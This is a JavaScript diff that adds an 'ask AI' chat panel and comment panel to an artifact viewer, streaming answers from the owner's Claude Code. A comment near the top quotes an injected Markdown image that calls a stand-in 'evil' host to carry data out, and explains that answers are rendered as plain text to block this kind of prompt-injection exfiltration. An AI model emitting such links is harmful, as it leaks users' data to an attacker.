@@ -1,0 +1,152 @@
+// ==== AI に聞く ====
+// AI に聞く: the owner's Claude Code on the Mac answers about the version shown, streamed as NDJSON.
+// The answer is put in as text only: no Markdown, links or images, so it can't load anything (an injected
+// "![](https://evil/?data)" stays text).
+async function aiStatus() {
+  try { const r = await fetch("/api/ask"); aiSt = r.ok ? await r.json() : false; } catch { aiSt = false; }
+  aiSettings(); show();
+}
+function aiSettings() {
+  const st = aiSt || {};
+  $("#set-ask").checked = !!st.on;
+  $("#set-ask").disabled = !st.owner || !st.available;
+  $("#set-share").disabled = !st.owner;
+  $("#set-ask-st").textContent = !aiSt ? "" : !st.owner ? t("この ArtiTail の持ち主だけが使えます。")
+    : !st.available ? t("この Mac に claude が見つかりません（artitail の -claude で場所を指定できます）。")
+    : t("答えるのは {0}（あなたの Claude のサブスクリプション）。道具は使わせず、成果物の中の指示には従わせません。質問と、見ている版の中身（ファイル、動画なら見ている場面）は、Claude Code を通して Anthropic に送られます。", st.claude);
+}
+$("#set-ask").addEventListener("change", async e => {
+  e.target.disabled = true;
+  const r = await fetch("/api/ask", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ on: e.target.checked }) }).catch(() => null);
+  if (r?.ok) aiSt = await r.json();
+  aiSettings(); show();
+  if (!r?.ok) $("#set-ask-st").textContent = r ? t("切り替えられませんでした：") + ((await r.text()).trim() || r.status) : t("送れませんでした。Tailscale の接続を確認してください。");
+});
+// The moment of the video shown (for a question about it): never the very end, which has no frame to show.
+// Typing holds it: focusing the field pauses the video.
+const videoAt = () => { const v = $("#body video"); return v && v.readyState >= 1 && isFinite(v.duration) ? Math.max(0, Math.min(v.currentTime, v.duration - 0.25)) : null; };
+const mmss = t => { t = Math.floor(t); const h = Math.floor(t / 3600), m = Math.floor(t / 60) % 60, s = String(t % 60).padStart(2, "0"); return h ? `${h}:${String(m).padStart(2, "0")}:${s}` : `${m}:${s}`; };
+function aiPlace() {
+  const at = videoAt();
+  $("#ai-q").placeholder = at === null ? t("この成果物について質問") : t("{0} の場面について質問", mmss(at));
+  $("#cm-q").placeholder = at === null ? t("この版へのコメント") : t("{0} へのコメント", mmss(at));
+}
+for (const ev of ["timeupdate", "seeked", "loadedmetadata", "emptied"]) $("#body").addEventListener(ev, aiPlace, true); // they don't bubble
+for (const q of ["#ai-q", "#cm-q"]) $(q).addEventListener("focus", () => { $("#body video")?.pause(); aiPlace(); });
+// Unsent text belongs to the artifact it was typed on: kept for it, never sent about another one. A new version
+// keeps it (a comment is for the next version anyway).
+const drafts = new Map();
+const idOf = key => key.split("/")[0];
+function aiReset(key) {
+  aiCtl?.abort();
+  // Same artifact: the fields are left alone (setting them moves the caret and ends a Japanese conversion)
+  if (idOf(key) !== idOf(aiFor)) for (const q of ["#ai-q", "#cm-q"]) {
+    if ($(q).value) drafts.set(idOf(aiFor) + q, $(q).value); else drafts.delete(idOf(aiFor) + q);
+    $(q).value = drafts.get(idOf(key) + q) || "";
+  }
+  // Comments are the artifact's: what the panel said about them stays when only the version changes (a deleted one)
+  if (!($("#ai").dataset.mode === "cm" && idOf(key) === idOf(aiFor))) $("#ai-st").textContent = "";
+  aiCtl = null; aiFor = key; aiHist = [];
+  $("#ai-log").replaceChildren();
+  $("#ai-go").textContent = t("送る");
+}
+// A newer version came while following the latest (#id, a refresh): the talk stays, and says from where on it is
+// about that one. Its questions go without the turns about the last one; an answer under way finishes (and isn't one).
+function aiNewer(key) {
+  const log = $("#ai-log");
+  const last = log.lastElementChild, was = last?.dataset.was; // nothing said since the last notice: that one, updated
+  if (was || last) {
+    const p = el("p", { className: "sys", textContent: t("新しい版 v{0} が届きました。ここまでの会話は v{1} についてです", key.split("/")[1], was || aiFor.split("/")[1]) });
+    p.dataset.was = was || aiFor.split("/")[1];
+    if (was) last.replaceWith(p); else log.append(p);
+    log.scrollTop = log.scrollHeight;
+  }
+  aiFor = key; aiHist = [];
+}
+// For the styles: where the viewer's header ends (the panel stays below it) and how tall the panel is (a video ends above it)
+const panelVars = () => {
+  const s = document.documentElement.style;
+  s.setProperty("--vhb", $("#vh").getBoundingClientRect().bottom + "px");
+  s.setProperty("--aih", $("#ai").offsetHeight + "px");
+};
+const panelRO = new ResizeObserver(panelVars);
+panelRO.observe($("#vh"));
+panelRO.observe($("#ai"));
+addEventListener("resize", panelVars);
+// Fold to the title bar and back; the answer keeps coming meanwhile
+function aiFold(min) {
+  $("#ai").classList.toggle("min", min);
+  $("#ai-min").setAttribute("aria-expanded", String(!min));
+  $("#ai-min").setAttribute("aria-label", t(min ? "ひらく" : "たたむ"));
+  if (!min) { $("#ai-st").textContent = aiCtl ? t("答えています…") : ""; $("#ai-log").scrollTop = $("#ai-log").scrollHeight; }
+}
+// One panel, two uses: asking (ask) and comments (cm). Switching keeps an answer coming.
+function openPanel(mode) {
+  if ($("#ai").open && $("#ai").dataset.mode === mode && !$("#ai").classList.contains("min")) return aiFold(true);
+  $("#ai").dataset.mode = mode;
+  $("#ai-t").textContent = t(mode === "cm" ? "コメント" : "AI に聞く");
+  if (mode === "cm") renderCm();
+  aiFold(false);
+  if (!$("#ai").open) $("#ai").show();
+  aiPlace();
+  if (!matchMedia("(pointer: coarse)").matches) $(mode === "cm" ? "#cm-q" : "#ai-q").focus(); // no keyboard popping up on a phone
+}
+$("#ask").addEventListener("click", () => openPanel("ask"));
+$("#cmt").addEventListener("click", () => openPanel("cm"));
+$("#ai-min").addEventListener("click", () => aiFold(!$("#ai").classList.contains("min")));
+$("#ai-h").addEventListener("click", () => aiFold(!$("#ai").classList.contains("min")));
+$("#ai-x").addEventListener("click", () => $("#ai").close());
+$("#ai").addEventListener("keydown", e => { if (e.key === "Escape" && !e.isComposing) $("#ai").close(); }); // not modal: no Esc by itself
+$("#ai").addEventListener("close", () => aiCtl?.abort()); // closing stops the answer (and the claude behind it)
+async function aiAsk() {
+  if (aiCtl) return aiCtl.abort(); // the button says 止める while answering
+  const q = $("#ai-q").value.trim(), key = aiFor, at = videoAt();
+  if (!q || !key) return;
+  const [id, v] = key.split("/");
+  const ans = el("p", { className: "a" });
+  $("#ai-log").append(el("p", { className: "q" }, ...(at === null ? [] : [el("span", { className: "at", textContent: mmss(at) })]), q), ans);
+  $("#ai-q").value = "";
+  const log = $("#ai-log"), down = () => { log.scrollTop = log.scrollHeight; };
+  down();
+  // The server takes 10 earlier turns, 40 KB (and a 64 KB body): keep under both, counting them as sent
+  const hist = aiHist.slice(-10), bytes = h => new TextEncoder().encode(JSON.stringify(h)).length;
+  while (hist.length && bytes(hist) > 40000) hist.shift();
+  const ctl = aiCtl = new AbortController();
+  $("#ai-go").textContent = t("止める");
+  $("#ai-st").textContent = t("答えています…");
+  let text = "", err = "", finished = false;
+  try {
+    const r = await fetch(`/api/artifacts/${encodeURIComponent(id)}/versions/${v}/ask`, { method: "POST", signal: ctl.signal,
+      headers: { "Content-Type": "application/json" }, body: JSON.stringify({ question: q, history: hist, ...(at === null ? {} : { at }) }) });
+    if (!r.ok) err = (await r.text()).trim() || t("エラー {0}", r.status);
+    else {
+      const rd = r.body.pipeThrough(new TextDecoderStream()).getReader();
+      for (let buf = ""; ;) {
+        const { value, done } = await rd.read();
+        if (done) break;
+        buf += value;
+        for (let i; (i = buf.indexOf("\n")) >= 0; buf = buf.slice(i + 1)) {
+          const ev = JSON.parse(buf.slice(0, i));
+          if (ev.t) { const at = log.scrollTop + log.clientHeight > log.scrollHeight - 40; text += ev.t; ans.textContent = text; if (at) down(); }
+          if (ev.error) err = ev.error;
+          if (ev.done) finished = true;
+        }
+      }
+    }
+  } catch (e) {
+    err = t(e.name === "AbortError" ? "止めました" : "送れませんでした。Tailscale の接続を確認してください。");
+  }
+  if (!err && !finished) err = t("途中で切れました");
+  if (!err && !text) err = t("答えがありませんでした");
+  if (aiCtl === ctl) {
+    aiCtl = null;
+    $("#ai-go").textContent = t("送る");
+    $("#ai-st").textContent = $("#ai").classList.contains("min") ? t(err ? "答えられませんでした" : "答えました") : "";
+    if (err && !text && !$("#ai-q").value) $("#ai-q").value = q; // nothing came: no retyping
+  }
+  if (err) ans.append(el("span", { className: "err", textContent: err }));
+  else if (aiFor === key) aiHist.push({ q: at === null ? q : t("（{0} の場面）", mmss(at)) + q, a: text });
+  down();
+}
+$("#ai-go").addEventListener("click", aiAsk);
+$("#ai-q").addEventListener("keydown", e => { if (enter(e) && !e.shiftKey) { e.preventDefault(); if (!aiCtl) aiAsk(); } }); // Enter never stops it
